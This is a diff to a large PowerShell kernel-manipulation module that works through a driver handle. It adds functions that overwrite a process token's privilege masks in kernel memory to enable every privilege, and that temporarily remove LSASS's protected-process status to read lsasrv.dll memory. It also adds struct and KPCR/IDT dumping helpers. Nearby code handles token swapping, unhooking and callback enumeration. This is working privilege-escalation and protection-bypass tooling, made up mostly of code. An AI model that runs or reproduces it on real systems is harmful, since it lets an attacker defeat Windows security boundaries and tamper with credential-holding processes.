@@ -1266,7 +1266,8 @@ function Resolve-StructInfo {
     param (
         [string]  $BinaryPath     = "C:\Windows\System32\ntoskrnl.exe",
         [string[]]$TypeName       = @("_EPROCESS"),
-        [string]  $DownloadFolder = "C:\Symbols"
+        [string]  $DownloadFolder = "C:\Symbols",
+        [switch]$NoLog
     )
 
     # -- Phase 1: Parse PE headers --
@@ -1346,7 +1347,9 @@ function Resolve-StructInfo {
     # -- Phase 2: Download PDB if missing --
     $destination = Join-Path $DownloadFolder "$pdbName\$pdbGuid$pdbAge\$pdbName"
     if (-not (Test-Path $destination)) {
-        Write-Warning "PDB missing locally. Downloading..."
+        if (!$NoLog.IsPresent) {
+          Write-Warning "PDB missing locally. Downloading..."
+        }
         New-Item -ItemType Directory -Path (Split-Path $destination) -Force | Out-Null
         $url = "https://msdl.microsoft.com/download/symbols/$pdbName/$pdbGuid$pdbAge/$pdbName"
         Invoke-WebRequest -Uri $url -OutFile $destination -UserAgent "Microsoft-Symbol-Server/10.0.0.0"
@@ -1590,11 +1593,12 @@ function Resolve-StructInfo {
                 } finally {
                     [Marshal]::FreeHGlobal($pFC)
                 }
-
-                # Print struct header as info
-                Write-Host ""
-                Write-Host "  $tryName   Size: 0x$($structSize.ToString('X')) ($structSize bytes)   Fields: $childCount" -ForegroundColor Cyan
-                Write-Host ""
+                if (!$NoLog.IsPresent) {
+                  # Print struct header as info
+                  Write-Host ""
+                  Write-Host "  $tryName   Size: 0x$($structSize.ToString('X')) ($structSize bytes)   Fields: $childCount" -ForegroundColor Cyan
+                  Write-Host ""
+                }
 
                 $results += $fields
 
@@ -1602,7 +1606,9 @@ function Resolve-StructInfo {
             }
 
             if (-not $found) {
-                Write-Warning "Type not found: $name  (tried: $($tryNames -join ', '))"
+                if (!$NoLog.IsPresent) {
+                  Write-Warning "Type not found: $name  (tried: $($tryNames -join ', '))"
+                }
             }
         }
 
@@ -1614,6 +1620,192 @@ function Resolve-StructInfo {
 
     # -- Return fields directly --
     return $results
+}
+function Resolve-StructTree {
+    <#
+    .SYNOPSIS
+        BFS struct dump: flat main list, then sub-structs expanded in sections
+        sorted by field count (most important first).
+    .PARAMETER TypeName
+        Root struct type name (with or without leading underscore).
+    .PARAMETER MaxDepth
+        How many levels of sub-struct sections to expand. Default: 5.
+    .PARAMETER StopTypes
+        Types to treat as leaves (not expanded into their own section).
+    .EXAMPLE
+        Show-StructTree -TypeName 'KPCR' -MaxDepth 5
+    #>
+    [CmdletBinding()]
+    param(
+        [Parameter(Mandatory)]
+        [string]$TypeName,
+        [string]$FilePath = 'C:\windows\system32\ntoskrnl.exe',
+        [int]$MaxDepth = 5,
+        [string[]]$StopTypes = @(
+            'IRP','MDL','DEVICE_OBJECT','DEVICE_NODE','DRIVER_OBJECT',
+            'FILE_OBJECT','POP_FX_DEVICE','POP_FX_PLUGIN','POP_IRP_DATA',
+            'CM_RESOURCE_LIST','IO_RESOURCE_REQUIREMENTS_LIST',
+            'PENDING_RELATIONS_LIST_ENTRY','PNP_REBALANCE_TRACE_CONTEXT',
+            'DEVICE_NODE_IOMMU_EXTENSION','PO_DEVICE_NOTIFY','PO_IRP_MANAGER',
+            'PO_DIRECTED_DRIPS_STATE','IOP_IRP_STACK_PROFILER'
+        )
+    )
+
+    # Box-drawing (PS 5.1 safe)
+    $BRANCH = [string][char]0x251C + [string][char]0x2500 + [string][char]0x2500 + ' '
+    $LAST   = [string][char]0x2514 + [string][char]0x2500 + [string][char]0x2500 + ' '
+    $HLINE  = [string][char]0x2500
+
+    # State
+    $infoCache = @{}
+    $expanded  = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
+    $stopSet   = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
+    foreach ($st in $StopTypes) { [void]$stopSet.Add($st.TrimStart('_')) }
+    $stats = @{ Types = 0; Fields = 0; Sections = 0; Skipped = 0 }
+
+    # --- Helpers ---
+    function Get-CachedInfo ([string]$clean) {
+        if (-not $infoCache.ContainsKey($clean)) {
+            $infoCache[$clean] = @(Resolve-StructInfo -BinaryPath $FilePath -TypeName $clean 6>$null)
+        }
+        return $infoCache[$clean]
+    }
+
+    function Test-Scalar ([string]$name) {
+        if ($stopSet.Contains($name)) { return $true }
+        $name -match '^(U?INT\d*|U?LONG\d*|U?SHORT|U?CHAR|VOID|BOOL(EAN)?|BYTE|W?CHAR|WORD|DWORD|QWORD|SIZE_T|PVOID|HANDLE|NTSTATUS|HRESULT|KIRQL|KPRIORITY|CCHAR|KAFFINITY|KPROCESSOR_MODE|U?LARGE_INTEGER|SINGLE|DOUBLE|GUID|UNICODE_STRING|STRING|ANSI_STRING|EX_PUSH_LOCK|SLIST_HEADER|GROUP_AFFINITY|M128A|XSAVE_AREA_HEADER|CLIENT_ID|KAPC_STATE|RTL_RB_TREE|RTL_BALANCED_NODE|KDPC|KWAIT_STATUS_REGISTER|KLOCK_ENTRY|KSCB|COUNTER_READING)\b'
+    }
+
+    # Extract child type name from a Type string
+    function Get-ChildName ([string]$typeStr) {
+        if ($typeStr -match '(?:PTR\s*->\s*)?_([A-Za-z0-9_]+)') { return $Matches[1] }
+        return $null
+    }
+
+    # Format offset — handle '0x180', integer, '?', or junk
+    function Fmt-Off ($off) {
+        if ($null -eq $off) { return '0x???' }
+        if ($off -is [string]) {
+            if ($off.StartsWith('0x')) { return $off }
+            $parsed = 0
+            if ([int]::TryParse($off, [ref]$parsed)) { return '0x' + $parsed.ToString('X') }
+            return "0x($off)"
+        }
+        try { return '0x' + ([int]$off).ToString('X') } catch { return '0x???' }
+    }
+
+    # --- Print one section: flat field list for a type ---
+    # Returns list of child struct names that need their own sections
+    function Print-Section ([string]$clean) {
+        $fields = @(Get-CachedInfo $clean)
+        if ($fields.Count -eq 0) { return @() }
+
+        [void]$expanded.Add($clean)
+        $stats.Types++
+        $stats.Fields += $fields.Count
+
+        # Collect children that are struct types (non-scalar, non-expanded)
+        $pendingChildren = [System.Collections.Generic.List[object]]::new()
+
+        for ($i = 0; $i -lt $fields.Count; $i++) {
+            $f = $fields[$i]
+            if (-not $f) { continue }
+            $isLast = ($i -eq $fields.Count - 1)
+            $connector = if ($isLast) { $LAST } else { $BRANCH }
+
+            $offStr  = Fmt-Off $f.Offset
+            $namePad = $f.Name.PadRight(32)
+            $sizePad = "[$($f.Size)]".PadRight(8)
+
+            # Determine tag for this field
+            $tag = ''
+            $childName = Get-ChildName $f.Type
+            if ($childName -and -not (Test-Scalar $childName)) {
+                $childFields = @(Get-CachedInfo $childName)
+                if ($childFields.Count -gt 0) {
+                    if ($expanded.Contains($childName)) {
+                        $tag = "  >> see above"
+                    } else {
+                        $tag = "  ($($childFields.Count) fields)"
+                        # Queue for expansion if not already queued
+                        [void]$pendingChildren.Add([PSCustomObject]@{
+                            Name       = $childName
+                            FieldCount = $childFields.Count
+                        })
+                    }
+                }
+            }
+
+            Write-Host "  ${connector}${offStr}`t${namePad}${sizePad}$($f.Type)${tag}"
+        }
+
+        # Return unique children sorted by field count descending
+        $seen = [System.Collections.Generic.HashSet[string]]::new([System.StringComparer]::OrdinalIgnoreCase)
+        $unique = @()
+        foreach ($c in $pendingChildren) {
+            if (-not $expanded.Contains($c.Name) -and $seen.Add($c.Name)) {
+                $unique += $c
+            }
+        }
+        return @($unique | Sort-Object -Property FieldCount -Descending)
+    }
+
+    # === Main: BFS expansion ===
+    $root = $TypeName.TrimStart('_')
+    $rootFields = @(Get-CachedInfo $root)
+
+    # Header
+    Write-Host ''
+    Write-Host "  Struct Tree: _${root}  (BFS, MaxDepth ${MaxDepth})" -ForegroundColor Cyan
+    Write-Host "  $($HLINE * 60)" -ForegroundColor DarkGray
+
+    # Level 0: root section
+    Write-Host ''
+    Write-Host "  _${root}  ($($rootFields.Count) fields)" -ForegroundColor Yellow
+    Write-Host ''
+    $stats.Sections++
+    $queue = @(Print-Section $root)
+
+    # BFS: expand queued children level by level
+    $depth = 1
+    while ($queue.Count -gt 0 -and $depth -lt $MaxDepth) {
+        $nextQueue = @()
+        foreach ($item in $queue) {
+            if ($expanded.Contains($item.Name)) { continue }
+
+            $fields = @(Get-CachedInfo $item.Name)
+            if ($fields.Count -eq 0) { continue }
+
+            # Section header
+            Write-Host ''
+            Write-Host "  $($HLINE * 3) _$($item.Name)  ($($item.FieldCount) fields) $($HLINE * 3)" -ForegroundColor Yellow
+            Write-Host ''
+            $stats.Sections++
+
+            $children = @(Print-Section $item.Name)
+            $nextQueue += $children
+        }
+        $queue = $nextQueue
+        $depth++
+    }
+
+    # Count anything left unexpanded
+    if ($queue.Count -gt 0) {
+        $stats.Skipped = $queue.Count
+    }
+
+    # Summary
+    Write-Host ''
+    Write-Host "  $($HLINE * 60)" -ForegroundColor DarkGray
+    $parts = @(
+        "$($stats.Sections) sections"
+        "$($stats.Types) types"
+        "$($stats.Fields) fields"
+    )
+    if ($stats.Skipped -gt 0) { $parts += "$($stats.Skipped) not expanded (depth limit)" }
+    if ($StopTypes.Count -gt 0) { $parts += "$($StopTypes.Count) stop-types" }
+    Write-Host "  $($parts -join '  |  ')" -ForegroundColor DarkGray
+    Write-Host ''
 }
 function Format-HexView {
     [CmdletBinding(DefaultParameterSetName = "ByteArray")]
@@ -4105,6 +4297,315 @@ function Set-ProcessToken {
 
     $Results = Write-KernelVaMemory -Handle $Handle -TargetVA ($Eproc + $tokenOffset) -Bytes $tokenBytes
     $Results.Status.Success
+}
+function Set-ProcessPrivileges {
+    param(
+        [Parameter(Mandatory)]
+        [Int64]$Handle,
+
+        [Parameter(Mandatory)]
+        [int]$ProcessId,
+
+        [ValidateSet('List','EnableAll','DisableAll','Enable','Disable','Default')]
+        [string]$Action = 'List',
+
+        [string]$PrivilegeName,
+        [switch]$Offline
+    )
+    $privNames = @{}
+    if ($Offline.IsPresent) {
+        $privNames = @{
+            2  = 'SeCreateTokenPrivilege';            3  = 'SeAssignPrimaryTokenPrivilege'
+            4  = 'SeLockMemoryPrivilege';             5  = 'SeIncreaseQuotaPrivilege'
+            6  = 'SeMachineAccountPrivilege';         7  = 'SeTcbPrivilege'
+            8  = 'SeSecurityPrivilege';               9  = 'SeTakeOwnershipPrivilege'
+            10 = 'SeLoadDriverPrivilege';             11 = 'SeSystemProfilePrivilege'
+            12 = 'SeSystemtimePrivilege';             13 = 'SeProfileSingleProcessPrivilege'
+            14 = 'SeIncreaseBasePriorityPrivilege';   15 = 'SeCreatePagefilePrivilege'
+            16 = 'SeCreatePermanentPrivilege';        17 = 'SeBackupPrivilege'
+            18 = 'SeRestorePrivilege';                19 = 'SeShutdownPrivilege'
+            20 = 'SeDebugPrivilege';                  21 = 'SeAuditPrivilege'
+            22 = 'SeSystemEnvironmentPrivilege';      23 = 'SeChangeNotifyPrivilege'
+            24 = 'SeRemoteShutdownPrivilege';         25 = 'SeUndockPrivilege'
+            26 = 'SeSyncAgentPrivilege';              27 = 'SeEnableDelegationPrivilege'
+            28 = 'SeManageVolumePrivilege';           29 = 'SeImpersonatePrivilege'
+            30 = 'SeCreateGlobalPrivilege';           31 = 'SeTrustedCredManAccessPrivilege'
+            32 = 'SeRelabelPrivilege';                33 = 'SeIncreaseWorkingSetPrivilege'
+            34 = 'SeTimeZonePrivilege';               35 = 'SeCreateSymbolicLinkPrivilege'
+            36 = 'SeDelegateSessionUserImpersonatePrivilege'
+        }
+    }
+    else {
+        Scan-PrivilegesTables -Handle ([IntPtr]$Handle) -IncludeWideNames |
+            ForEach-Object { $privNames[[Int32]$_.LuidLow] = $_.Name }
+    }
+
+    # --- resolve offsets from PDB ---
+    $tokenOffset = [Convert]::ToInt64(
+        (Resolve-StructInfo -TypeName '_EPROCESS' -NoLog |
+         Where-Object Name -eq 'Token' |
+         Select-Object -ExpandProperty Offset), 16)
+
+    $privBase = [Convert]::ToInt64(
+        (Resolve-StructInfo -TypeName '_TOKEN' -NoLog |
+         Where-Object Name -eq 'Privileges' |
+         Select-Object -ExpandProperty Offset), 16)
+
+    $privFields = Resolve-StructInfo -TypeName '_SEP_TOKEN_PRIVILEGES' -NoLog
+    $offPresent = $privBase + [Convert]::ToInt64(($privFields | Where-Object Name -eq 'Present'          | Select-Object -ExpandProperty Offset), 16)
+    $offEnabled = $privBase + [Convert]::ToInt64(($privFields | Where-Object Name -eq 'Enabled'          | Select-Object -ExpandProperty Offset), 16)
+    $offDefault = $privBase + [Convert]::ToInt64(($privFields | Where-Object Name -eq 'EnabledByDefault' | Select-Object -ExpandProperty Offset), 16)
+
+    # --- resolve EPROCESS from PID ---
+    $eprocVA = Get-ProcessEprocess -Handle $Handle -ProcessId $ProcessId |
+               Select-Object -ExpandProperty EprocessAddress
+
+    if (-not $eprocVA) { Write-Error "Failed to resolve EPROCESS for PID $ProcessId"; return }
+
+    # --- resolve Token VA ---
+    $tokenRaw = Invoke-VARead -Handle $Handle -VA ([Int64]$eprocVA + $tokenOffset) -AsLong
+    $tokenVA  = $tokenRaw -band ([Int64]0xFFFFFFFFFFFFFFF0)
+
+    $eprocHex = '{0:X16}' -f [BitConverter]::ToUInt64([BitConverter]::GetBytes([Int64]$eprocVA), 0)
+    $tokenHex = '{0:X16}' -f [BitConverter]::ToUInt64([BitConverter]::GetBytes([Int64]$tokenVA), 0)
+
+    #Write-Host "EPROCESS : 0x$eprocHex" -ForegroundColor Cyan
+    #Write-Host "Token    : 0x$tokenHex"  -ForegroundColor Cyan
+    #Write-Host "Offsets  : Token=0x$('{0:X}' -f $tokenOffset)  Present=0x$('{0:X}' -f $offPresent)  Enabled=0x$('{0:X}' -f $offEnabled)" -ForegroundColor DarkGray
+
+    # --- read current privilege masks ---
+    $present = Invoke-VARead -Handle $Handle -VA ($tokenVA + $offPresent) -AsLong
+    $enabled = Invoke-VARead -Handle $Handle -VA ($tokenVA + $offEnabled) -AsLong
+    $default = Invoke-VARead -Handle $Handle -VA ($tokenVA + $offDefault) -AsLong
+
+    switch ($Action) {
+
+        'EnableAll' {
+            $bytes = [BitConverter]::GetBytes([Int64](-1))  # 0xFFFFFFFFFFFFFFFF
+            Write-KernelVaMemory -Handle $Handle -TargetVA ([Int64]($tokenVA + $offEnabled)) -Bytes $bytes | Out-Null
+            Write-Host "[+] All privileges ENABLED" -ForegroundColor Green
+            $enabled = [Int64](Invoke-VARead -Handle $Handle -VA ($tokenVA + $offEnabled) -AsLong)
+        }
+
+        'DisableAll' {
+            $bytes = [BitConverter]::GetBytes([Int64]0)
+            Write-KernelVaMemory -Handle $Handle -TargetVA ([Int64]($tokenVA + $offEnabled)) -Bytes $bytes | Out-Null
+            Write-Host "[-] All privileges DISABLED" -ForegroundColor Yellow
+            $enabled = [Int64](Invoke-VARead -Handle $Handle -VA ($tokenVA + $offEnabled) -AsLong)
+        }
+
+        'Enable' {
+            if (-not $PrivilegeName) { Write-Error "-PrivilegeName required"; return }
+            $bit = ($privNames.GetEnumerator() |
+                Where-Object { $_.Value -eq $PrivilegeName } |
+                Select-Object -ExpandProperty Key -First 1)
+            if ($null -eq $bit) { Write-Error "Unknown: $PrivilegeName"; return }
+            $mask = [UInt64]1 -shl $bit
+
+            # set Present bit
+            $present = $present -bor $mask
+            $bytes = [BitConverter]::GetBytes([Int64]$present)
+            Write-KernelVaMemory -Handle $Handle -TargetVA ([Int64]($tokenVA + $offPresent)) -Bytes $bytes | Out-Null
+
+            # set Enabled bit
+            $enabled = $enabled -bor $mask
+            $bytes = [BitConverter]::GetBytes([Int64]$enabled)
+            Write-KernelVaMemory -Handle $Handle -TargetVA ([Int64]($tokenVA + $offEnabled)) -Bytes $bytes | Out-Null
+
+            Write-Host "[+] $PrivilegeName ENABLED (bit $bit)" -ForegroundColor Green
+            $present = [Int64](Invoke-VARead -Handle $Handle -VA ($tokenVA + $offPresent) -AsLong)
+            $enabled = [Int64](Invoke-VARead -Handle $Handle -VA ($tokenVA + $offEnabled) -AsLong)
+        }
+
+        'Disable' {
+            if (-not $PrivilegeName) { Write-Error "-PrivilegeName required"; return }
+            $bit = 2..36 | Where-Object { $privNames[$_] -eq $PrivilegeName }
+            if ($null -eq $bit) { Write-Error "Unknown: $PrivilegeName"; return }
+            $enabled = $enabled -band (-bnot ([UInt64]1 -shl $bit))
+            $bytes = [BitConverter]::GetBytes([Int64]$enabled)
+            Write-KernelVaMemory -Handle $Handle -TargetVA ([Int64]($tokenVA + $offEnabled)) -Bytes $bytes | Out-Null
+            Write-Host "[-] $PrivilegeName DISABLED (bit $bit)" -ForegroundColor Yellow
+            $enabled = [Int64](Invoke-VARead -Handle $Handle -VA ($tokenVA + $offEnabled) -AsLong)
+        }
+
+        'Default' {
+            $bytes = [BitConverter]::GetBytes([Int64]$default)
+            Write-KernelVaMemory -Handle $Handle -TargetVA ([Int64]($tokenVA + $offEnabled)) -Bytes $bytes | Out-Null
+            Write-Host "[*] Privileges reset to DEFAULT" -ForegroundColor Cyan
+            $enabled = [Int64](Invoke-VARead -Handle $Handle -VA ($tokenVA + $offEnabled) -AsLong)
+        }
+    }
+
+    # --- output table ---
+    $RetObj = for ($bit = 2; $bit -le 36; $bit++) {
+        if (-not $privNames.ContainsKey($bit)) { continue }
+        $mask = [UInt64]1 -shl $bit
+        [PSCustomObject]@{
+            Bit       = $bit
+            Privilege = $privNames[$bit]
+            Present   = ($present -band $mask) -ne 0
+            State     = if (($enabled -band $mask) -ne 0) { 'Enabled' } else { 'Disabled' }
+            Default   = ($default -band $mask) -ne 0
+        }
+    }
+    return $RetObj
+}
+function Scan-PrivilegesTables {
+    [CmdletBinding()]
+    [OutputType([PSCustomObject[]])]
+    param(
+        [Parameter(Mandatory)]
+        [ValidateNotNull()]
+        [IntPtr] $Handle,
+
+        [Int64] $LsasrvBase = 0,
+
+        [ValidateNotNullOrEmpty()]
+        [string] $BinaryPath = 'C:\Windows\System32\lsasrv.dll',
+
+        [ValidateNotNullOrEmpty()]
+        [string] $PrimarySymbol = 'AdtpKnownPrivilege',
+
+        [ValidateNotNullOrEmpty()]
+        [string] $FallbackSymbol = 'LsapKnownPrivilege',
+
+        [ValidateRange(1, 512)]
+        [int] $EntryCount = 35,
+
+        [ValidateNotNullOrEmpty()]
+        [string] $RestoreSigner = 'Lsa',
+
+        [ValidateNotNullOrEmpty()]
+        [string] $RestoreType = 'PP',
+
+        [switch] $IncludeWideNames
+    )
+
+    # 1. PID is fine; skip $proc.Modules (blocked on PPL)
+    $proc = Get-Process -Name 'lsass' -ErrorAction Stop | Select-Object -First 1
+    if (-not $proc) {
+        throw 'lsass process not found.'
+    }
+    $procId = [int]$proc.Id
+
+    # Resolve RVA from PDB/binary (no process handle needed)
+    $rva = $null
+    $resolvedName = $PrimarySymbol
+    foreach ($sym in @($PrimarySymbol, $FallbackSymbol)) {
+        try {
+            $val = [Int64](Resolve-SymbolRva -BinaryPath $BinaryPath -FunctionName $sym)
+            if ($val -gt 0) {
+                $rva = $val
+                $resolvedName = $sym
+                break
+            }
+        }
+        catch {
+            Write-Verbose "Symbol '$sym' did not resolve: $($_.Exception.Message)"
+        }
+    }
+
+    if ($null -eq $rva) {
+        throw "Could not resolve RVA for '$PrimarySymbol' or '$FallbackSymbol'."
+    }
+
+    # 2. Guarded unlock + privilege elevation + base lookup (if not passed) + memory read
+    $stride       = 0x18
+    $span         = $EntryCount * $stride
+    $procUnlocked = $false
+    $privsEnabled = $false
+    $res          = $null
+    $baseVa       = $LsasrvBase
+    $sw           = [System.Diagnostics.Stopwatch]::New()
+
+    try {
+        Set-ProcessProtection -Handle $Handle -ProcessId $procId -Signer None -Type None -NoLog | Out-Null
+        $procUnlocked = $true
+
+        #Get-TokenPrivileges -Handle $Handle -ProcessId $PID -Action EnableAll | Out-Null
+        #$privsEnabled = $true
+
+        if ($baseVa -le 0) {
+            # Replace with your driver's module-base helper if you have one;
+            # once unlocked, .Modules may succeed or still fail depending on handle rights.
+            $lsaMod = (Get-Process -Id $procId -ErrorAction Stop).Modules |
+                Where-Object { $_.ModuleName -eq 'lsasrv.dll' } |
+                Select-Object -First 1
+            if (-not $lsaMod) {
+                throw "Unable to resolve lsasrv.dll base for PID $procId; pass -LsasrvBase."
+            }
+            $baseVa = [Int64]$lsaMod.BaseAddress
+        }
+
+        $targetVa = $baseVa + $rva
+
+        $sw.Start()
+        $res = Read-ProcessMemory -Handle $Handle -ProcessId $procId -TargetAddress $targetVa -Size $span
+        $sw.Stop()
+    }
+    catch {
+        if ($sw.IsRunning) { $sw.Stop() }
+        throw "Failed during unlock/read for PID ${procId}: $($_.Exception.Message)"
+    }
+    finally {
+        if ($procUnlocked) {
+            try {
+                Set-ProcessProtection -Handle $Handle -ProcessId $procId -Signer $RestoreSigner -Type $RestoreType -NoLog | Out-Null
+            }
+            catch {
+                Write-Warning "Failed to restore protection on PID ${procId}: $($_.Exception.Message)"
+            }
+        }
+
+        if ($privsEnabled) {
+            try {
+                Get-TokenPrivileges -Handle $Handle -ProcessId $PID -Action Default | Out-Null
+            }
+            catch {
+                Write-Warning "Failed to restore token privileges on PID ${PID}: $($_.Exception.Message)"
+            }
+        }
+    }
+
+    if (-not $res -or -not $res.Status.Success -or -not $res.Bytes) {
+        $ntStatus = if ($res) { $res.Status.NTSTATUS } else { 'n/a' }
+        throw "Read-ProcessMemory failed at $resolvedName (RVA 0x$($rva.ToString('X')), NTSTATUS: $ntStatus)."
+    }
+
+    $buf = [byte[]]$res.Bytes
+    $elapsedSec = $sw.Elapsed.TotalSeconds
+    $mbPerSec = if ($elapsedSec -gt 0) { ($buf.Length / 1MB) / $elapsedSec } else { 0.0 }
+    Write-Verbose ("{0} @ 0x{1:X}: {2} bytes in {3:N3}s ({4:N2} MB/s)" -f $resolvedName, $rva, $buf.Length, $elapsedSec, $mbPerSec)
+
+    $slotCount = [Math]::Floor($buf.Length / $stride)
+    for ($i = 0; $i -lt $slotCount; $i++) {
+        $off     = $i * $stride
+        $len     = [BitConverter]::ToUInt16($buf, $off)
+        $maxLen  = [BitConverter]::ToUInt16($buf, $off + 2)
+        $strVa   = [BitConverter]::ToInt64($buf, $off + 8)
+        $luidLow = [BitConverter]::ToUInt32($buf, $off + 16)
+        $luidHi  = [BitConverter]::ToUInt32($buf, $off + 20)
+
+        $name = $null
+        if ($IncludeWideNames -and $len -gt 0 -and $len -le 256 -and $strVa -gt 0) {
+            $strRes = Read-ProcessMemory -Handle $Handle -ProcessId $procId -TargetAddress $strVa -Size $len
+            if ($strRes -and $strRes.Status.Success -and $strRes.Bytes) {
+                $name = [System.Text.Encoding]::Unicode.GetString([byte[]]$strRes.Bytes).TrimEnd("`0")
+            }
+        }
+
+        [PSCustomObject]@{
+            Symbol   = $resolvedName
+            Rva      = '0x{0:X}' -f ($rva + $off)
+            Index    = $i
+            Length   = $len
+            MaxLen   = $maxLen
+            StrVa    = '0x{0:X}' -f $strVa
+            LuidLow  = $luidLow
+            LuidHigh = $luidHi
+            Name     = $name
+        }
+    }
 }
 
 # UnHook
@@ -8067,8 +8568,8 @@ function Enum-Callback {
 
                 $callback    = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x58) -BlockSize 8 -AsLong
                 $cbContext   = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x50) -BlockSize 8 -AsLong
-                $flags       = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x62) -BlockSize 2 -AsShort
-                $enableMask  = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x64) -BlockSize 4 -AsInt
+                $flags       = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x62) -BlockSize 8 -AsShort
+                $enableMask  = Invoke-VARead -Handle $Handle -VA ($entryVA + 0x64) -BlockSize 8 -AsByte
 
                 $modName = Resolve-CallbackName -VA $callback
 
@@ -8076,12 +8577,12 @@ function Enum-Callback {
                     Slot            = $prov.GlobalSlot
                     Provider        = $prov.SymbolName -replace '(Etw|ProvRegHandle|RegHandle)',''
                     GUID            = $prov.GUID
-                    Callback        = "0x{0:X}" -f $callback
+                    Callback        = "0x{0:X}"  -f $callback
                     Module          = $modName
-                    CallbackContext = "0x{0:X}" -f $cbContext
+                    CallbackContext = "0x{0:X}"  -f $cbContext
                     Flags           = "0x{0:X4}" -f $flags
                     EnableMask      = "0x{0:X8}" -f $enableMask
-                    EntryAddr       = "0x{0:X}" -f $entryVA
+                    EntryAddr       = "0x{0:X}"  -f $entryVA
                 }
             }
 
@@ -8145,7 +8646,7 @@ function Enum-FltMgrCallbacks {
         [int]$Off_Inst_Altitude       = 0x50,   # _FLT_INSTANCE.Altitude (UNICODE_STRING)
         [int]$Off_Inst_FilterLink     = 0x70,   # _FLT_INSTANCE.FilterLink (LIST_ENTRY)
         [int]$Off_Inst_CallbackNodes  = 0xA0,   # _FLT_INSTANCE.CallbackNodes[50] (ptr array)
-        [int]$InstanceBulkSize        = 0x228,  # Read once: covers Volume..CallbackNodes[49]
+        [int]$InstanceBulkSize        = 0x230,  # Read once: covers Volume..CallbackNodes[49]
 
         # -- _FLT_VOLUME --
         [int]$Off_Vol_DeviceName      = 0x60,   # _FLT_VOLUME.DeviceName (UNICODE_STRING)
@@ -9997,6 +10498,496 @@ enum CodeIntegrityOptions {
     TestSignTrustedByPolicy = 0x1000000   # WDAC policy trusts TestSign EKU. Not confirmed in this build.
 }
 #endregion
+#region CPU
+function Get-KpcrInfo {
+    <#
+    .SYNOPSIS
+        Reads per-processor KPCR / KPRCB structures via MSR 0xC0000101 (IA32_GS_BASE).
+    .DESCRIPTION
+        For each logical processor (or a specific one), reads MSR IA32_GS_BASE to obtain
+        the KPCR virtual address, then bulk-reads the KPCR header and embedded KPRCB fields.
+        Optionally parses IDT entries (256 x KIDTENTRY64), GDT entries, and TSS (KTSS64).
+        Flags hooked IDT ISRs by resolving each address against loaded kernel modules.
+    .PARAMETER Handle
+        Driver handle from Get-DriverHandle.
+    .PARAMETER ProcessorIndex
+        Zero-based processor index. Default: all processors.
+    .PARAMETER IncludeIDT
+        Parse and return IDT entries (256 interrupt gates). Flags ISRs outside ntoskrnl.
+    .PARAMETER IncludeGDT
+        Parse and return GDT entries with correct 8/16-byte stride handling.
+    .PARAMETER IncludeTSS
+        Parse and return TSS64 (RSP0-2, IST1-7, IoMapBase) from TssBase.
+    .EXAMPLE
+        Get-KpcrInfo -Handle $h | Format-List
+    .EXAMPLE
+        Get-KpcrInfo -Handle $h -ProcessorIndex 0 -IncludeIDT | Select-Object -ExpandProperty IDT | Where-Object Hooked
+    .EXAMPLE
+        $r = Get-KpcrInfo -Handle $h -ProcessorIndex 0 -IncludeGDT -IncludeTSS
+        $r.GDT | Format-Table -AutoSize
+        $r.TSS | Format-List
+    #>
+    [CmdletBinding()]
+    param(
+        [Parameter(Mandatory)]
+        [IntPtr]$Handle,
+
+        [Parameter()]
+        [Int32]$ProcessorIndex = -1,
+
+        [switch]$IncludeIDT,
+        [switch]$IncludeGDT,
+        [switch]$IncludeTSS
+    )
+
+    Assert-KernelHandle $Handle
+
+    # -- Processor count -----------------------------------------------
+    $cpuCount = [Environment]::ProcessorCount
+    if ($ProcessorIndex -ge $cpuCount) {
+        Write-Error "ProcessorIndex $ProcessorIndex exceeds processor count ($cpuCount)"
+        return
+    }
+
+    $cores = if ($ProcessorIndex -ge 0) { @($ProcessorIndex) } else { 0..($cpuCount - 1) }
+    $results = @()
+
+    foreach ($core in $cores) {
+        # -- Step 1: Read MSR IA32_GS_BASE (0xC0000101) ----------------
+        $msr = Read-CpuMsr -Handle $Handle -MsrIndex 0xC0000101 -CoreIndex $core
+        if (-not $msr -or $msr.Value -eq 0) {
+            Write-Warning "Core $core : Failed to read IA32_GS_BASE"
+            continue
+        }
+        $kpcrVA = $msr.Value
+
+        # -- Step 2: Bulk read KPCR header (0x180 bytes) ---------------
+        $kpcrBytes = Read-KernelSafe -Handle $Handle -VA $kpcrVA -Size 0x180
+        if (-not $kpcrBytes) {
+            Write-Warning "Core $core : Failed to read KPCR at 0x$($kpcrVA.ToString('X16'))"
+            continue
+        }
+
+        # Parse KPCR fields
+        $gdtBase     = [BitConverter]::ToInt64($kpcrBytes, 0x00)
+        $tssBase     = [BitConverter]::ToInt64($kpcrBytes, 0x08)
+        $userRsp     = [BitConverter]::ToUInt64($kpcrBytes, 0x10)
+        $selfPtr     = [BitConverter]::ToInt64($kpcrBytes, 0x18)
+        $prcbPtr     = [BitConverter]::ToInt64($kpcrBytes, 0x20)
+        $idtBase     = [BitConverter]::ToInt64($kpcrBytes, 0x38)
+        $irql        = $kpcrBytes[0x50]
+        $obsoleteNum = $kpcrBytes[0x52]
+        $majorVer    = [BitConverter]::ToUInt16($kpcrBytes, 0x60)
+        $minorVer    = [BitConverter]::ToUInt16($kpcrBytes, 0x62)
+        $stallScale  = [BitConverter]::ToUInt32($kpcrBytes, 0x64)
+        $l2CacheSize = [BitConverter]::ToUInt32($kpcrBytes, 0xBC)
+        $kdVerBlock  = [BitConverter]::ToInt64($kpcrBytes, 0x108)
+
+        # SelfPtr validation
+        $selfValid = ($selfPtr -eq $kpcrVA)
+
+        # -- Step 3: Bulk read KPRCB (at KPCR+0x180) ------------------
+        $prcbReadSize = 0x85A8
+        $prcbBytes = Read-KernelSafe -Handle $Handle -VA ($kpcrVA + 0x180) -Size $prcbReadSize
+        if (-not $prcbBytes -or $prcbBytes.Length -lt 0xD4) {
+            Write-Warning "Core $core : Failed to read KPRCB at 0x$(($kpcrVA + 0x180).ToString('X16'))"
+            continue
+        }
+
+        # Parse KPRCB fields
+        $mxCsr          = [BitConverter]::ToUInt32($prcbBytes, 0x00)
+        $interruptReq   = $prcbBytes[0x06]
+        $currentThread  = [BitConverter]::ToInt64($prcbBytes, 0x08)
+        $nextThread     = [BitConverter]::ToInt64($prcbBytes, 0x10)
